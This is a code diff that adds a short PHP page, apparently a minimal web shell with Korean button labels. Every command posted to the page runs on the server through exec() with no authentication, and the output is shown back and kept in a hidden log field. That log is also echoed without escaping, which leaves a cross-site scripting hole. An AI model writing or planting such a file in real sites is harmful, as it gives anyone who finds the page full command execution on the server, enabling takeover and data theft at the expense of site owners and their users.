@@ -1,0 +1,17 @@
+<?php
+    $log = isset($_POST['log'])?$_POST['log']:"";
+    if(isset($_POST['command'])){
+        exec($_POST['command'],$tmp);
+        $log = implode("<br>", $tmp)."<hr>".$log;
+    }
+?>
+<form action="" method="post">
+    command : <input type="text" name="command" value="">
+    <input type="hidden" name="log" value="<?=$log?>" >
+    <input type="submit" value="실행">
+</form>
+<form action="" method="post">
+    <input type="hidden" name="log" value="" >
+    <input type="submit" value="로그삭제">
+</form>
+<?=$log?>
